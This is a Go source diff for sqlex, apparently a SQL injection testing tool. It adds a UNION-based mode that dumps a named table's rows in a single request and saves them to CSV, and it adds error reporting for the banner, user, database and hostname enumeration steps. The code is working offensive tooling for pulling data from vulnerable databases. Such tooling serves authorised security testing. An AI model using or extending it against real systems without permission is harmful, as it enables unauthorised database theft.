@@ -4,6 +4,7 @@ import (
 	"context"
 	"fmt"
 	"net/http"
+	"os"
 	"strconv"
 	"strings"
 	"time"
@@ -11,6 +12,7 @@ import (
 	"github.com/SobhanYasami/sqlex/internal/config"
 	"github.com/SobhanYasami/sqlex/internal/detection"
 	"github.com/SobhanYasami/sqlex/internal/enumeration"
+	"github.com/SobhanYasami/sqlex/internal/extract"
 	"github.com/SobhanYasami/sqlex/internal/inject"
 	"github.com/SobhanYasami/sqlex/internal/oast"
 	"github.com/SobhanYasami/sqlex/internal/payloads"
@@ -288,7 +290,7 @@ func (e *Engine) Run(ctx context.Context) error {
 
 	// -- Enumerate --
 
-	if cfg.UnionCols || cfg.UnionChar {
+	if cfg.UnionCols || cfg.UnionChar || cfg.UnionDump {
 		e.probeUnionColumns(ctx, injResult, headers)
 	}
 
@@ -296,6 +298,8 @@ func (e *Engine) Run(ctx context.Context) error {
 		res, err := e.enum.FetchBanner(ctx, cfg, e.rs, e.client, base, attack01, headers, param, injType, vector, vectorType, sessionPath)
 		if err == nil && res.OK {
 			green.Fprintf(color.Output, "[INFO] banner: '%s'\n", res.Result)
+		} else {
+			reportEnumFailure("--banner", res, err)
 		}
 	}
 
@@ -303,6 +307,8 @@ func (e *Engine) Run(ctx context.Context) error {
 		res, err := e.enum.FetchCurrentUser(ctx, cfg, e.rs, e.client, base, attack01, headers, param, injType, vector, vectorType, sessionPath)
 		if err == nil && res.OK {
 			green.Fprintf(color.Output, "[INFO] current user: '%s'\n", res.Result)
+		} else {
+			reportEnumFailure("--current-user", res, err)
 		}
 	}
 
@@ -310,6 +316,8 @@ func (e *Engine) Run(ctx context.Context) error {
 		res, err := e.enum.FetchCurrentDB(ctx, cfg, e.rs, e.client, base, attack01, headers, param, injType, vector, vectorType, sessionPath)
 		if err == nil && res.OK {
 			green.Fprintf(color.Output, "[INFO] current database: '%s'\n", res.Result)
+		} else {
+			reportEnumFailure("--current-db", res, err)
 		}
 	}
 
@@ -317,6 +325,8 @@ func (e *Engine) Run(ctx context.Context) error {
 		res, err := e.enum.FetchHostname(ctx, cfg, e.rs, e.client, base, attack01, headers, param, injType, vector, vectorType, sessionPath)
 		if err == nil && res.OK {
 			green.Fprintf(color.Output, "[INFO] hostname: '%s'\n", res.Result)
+		} else {
+			reportEnumFailure("--hostname", res, err)
 		}
 	}
 
@@ -482,6 +492,7 @@ func (e *Engine) emitFinding(res *detection.InjectionResult, injType string, hea
 	f.ElapsedSecs = time.Since(e.start).Seconds()
 
 	f.SecondURL = cfg.SecondURL
+	f.Invocation = report.Invocation(os.Args)
 
 	// Rebuild the exact injected request for the PoC, plus a matched control
 	// request whose only difference is that the injected condition is false.
@@ -492,6 +503,12 @@ func (e *Engine) emitFinding(res *detection.InjectionResult, injType string, hea
 
 	if res.Evidence != "" {
 		fmt.Fprintf(color.Output, "  Evidence : %s\n", res.Evidence)
+	}
+	// Where the finding came from is worth saying on the console -- it explains
+	// why the run was cheap -- but it is not evidence, so it is printed here
+	// rather than folded into the field the report renders.
+	if res.Resumed {
+		fmt.Fprintf(color.Output, "  Source   : replayed from session file (no re-detection)\n")
 	}
 	bold.Fprintf(color.Output, "\n[POC] %s\n\n", f.CurlPoC)
 
@@ -508,6 +525,25 @@ func (e *Engine) emitFinding(res *detection.InjectionResult, injType string, hea
 		} else {
 			cyan.Fprintf(color.Output, "[INFO] markdown report written to %s\n", cfg.ReportFile)
 		}
+	}
+}
+
+// reportEnumFailure explains why a requested identity lookup produced nothing.
+//
+// These four steps used to swallow both the error and an empty result, so a run
+// asked for --banner and got silence: no value, no reason, no indication the
+// flag had been honoured at all. Every other enumeration step reports its
+// failures, and a blind extraction has too many ways to come back empty --
+// unreadable view, unsupported payload for the back end, a length probe that
+// found no answer -- for "nothing printed" to be a usable outcome.
+func reportEnumFailure(flag string, res extract.PayloadResponse, err error) {
+	switch {
+	case err != nil:
+		red.Fprintf(color.Error, "[ERROR] %s: %s\n", flag, err)
+	case res.Error != "":
+		yellow.Fprintf(color.Output, "[WARNING] %s: %s\n", flag, res.Error)
+	default:
+		yellow.Fprintf(color.Output, "[WARNING] %s: no value returned\n", flag)
 	}
 }
 
@@ -581,7 +617,7 @@ func (e *Engine) printRunStats() {
 func wantsEnumeration(cfg *config.Config) bool {
 	return cfg.GetBanner || cfg.CurrentUser || cfg.CurrentDB || cfg.Hostname ||
 		cfg.GetDBs || cfg.GetTables || cfg.GetColumns || cfg.Dump || cfg.CountOnly ||
-		cfg.UnionCols || cfg.UnionChar
+		cfg.UnionCols || cfg.UnionChar || cfg.UnionDump
 }
 
 // probeUnionColumns runs the UNION/ORDER BY column-count ramps and reports
@@ -675,7 +711,7 @@ func (e *Engine) probeUnionColumns(ctx context.Context, injResult *detection.Inj
 	}
 	cyan.Fprintf(color.Output, "[INFO] union payload: %s\n", res.Payload)
 
-	if cfg.UnionChar {
+	if cfg.UnionChar || cfg.UnionDump {
 		e.probeUnionTextColumn(ctx, uctx, res.Count)
 	}
 }
@@ -725,6 +761,53 @@ func (e *Engine) probeUnionTextColumn(ctx context.Context, uctx union.Ctx, cols 
 			pluralCols(tres.ParsedOnly), verbBe(tres.ParsedOnly))
 	}
 	cyan.Fprintf(color.Output, "[INFO] union payload: %s\n", tres.Payload)
+
+	if cfg.UnionDump {
+		e.unionDump(ctx, uctx, tres.Columns[0], cols)
+	}
+}
+
+// unionDump is step three: read the rows out through the UNION. Unlike every
+// other extraction path in sqlex this is not inference — it is one request that
+// returns the whole table, which is the entire point of a UNION attack.
+func (e *Engine) unionDump(ctx context.Context, uctx union.Ctx, position, width int) {
+	cfg := e.cfg
+	if cfg.Table == "" {
+		red.Fprintln(color.Error, "[ERROR] --union-dump: name the table with -T")
+		return
+	}
+	dumpCols := utils.ToList(cfg.Columns)
+	if len(dumpCols) == 0 {
+		red.Fprintln(color.Error, "[ERROR] --union-dump: name the columns with -C")
+		return
+	}
+	dres, err := union.DumpTable(ctx, cfg, e.rs, e.client, uctx, cfg.Table, dumpCols, position, width)
+	if err != nil {
+		red.Fprintf(color.Error, "[ERROR] --union-dump: %s\n", err)
+		return
+	}
+	cyan.Fprintf(color.Output, "[INFO] union payload: %s\n", dres.Payload)
+	rows := make([]map[string]string, 0, len(dres.Rows))
+	for _, r := range dres.Rows {
+		m := make(map[string]string, len(dumpCols))
+		for i, c := range dumpCols {
+			m[c] = r[i]
+		}
+		rows = append(rows, m)
+	}
+	printTable("", cfg.Table, dumpCols, rows)
+	green.Fprintf(color.Output, "[INFO] %d rows read through column %d in a single request\n",
+		len(dres.Rows), position)
+	if dres.Truncated > 0 {
+		yellow.Fprintf(color.Output,
+			"[WARNING] %d fenced row(s) did not split into %d fields and were skipped; a value may contain the separator\n",
+			dres.Truncated, len(dumpCols))
+	}
+	var csvRows [][]string
+	csvRows = append(csvRows, dres.Rows...)
+	if err := e.sess.DumpToCSV(cfg.SessionDir, "", cfg.Table, dumpCols, csvRows); err == nil {
+		cyan.Fprintln(color.Output, "[INFO] data saved to CSV under session directory")
+	}
 }
 
 // pluralCols renders "column 2" or "columns 2, 3, 4".
@@ -878,7 +961,13 @@ func printInjectionFound(res *detection.InjectionResult) {
 }
 
 func printTable(database, table string, cols []string, rows []map[string]string) {
-	cyan.Fprintf(color.Output, "\n[INFO] dumping table '%s.%s' (%d rows)\n\n", database, table, len(rows))
+	// A UNION dump has no database qualifier to print; "'.users'" reads like a
+	// bug rather than a schema-less name.
+	qualified := table
+	if database != "" {
+		qualified = database + "." + table
+	}
+	cyan.Fprintf(color.Output, "\n[INFO] dumping table '%s' (%d rows)\n\n", qualified, len(rows))
 
 	// Compute column widths
 	widths := make(map[string]int, len(cols))
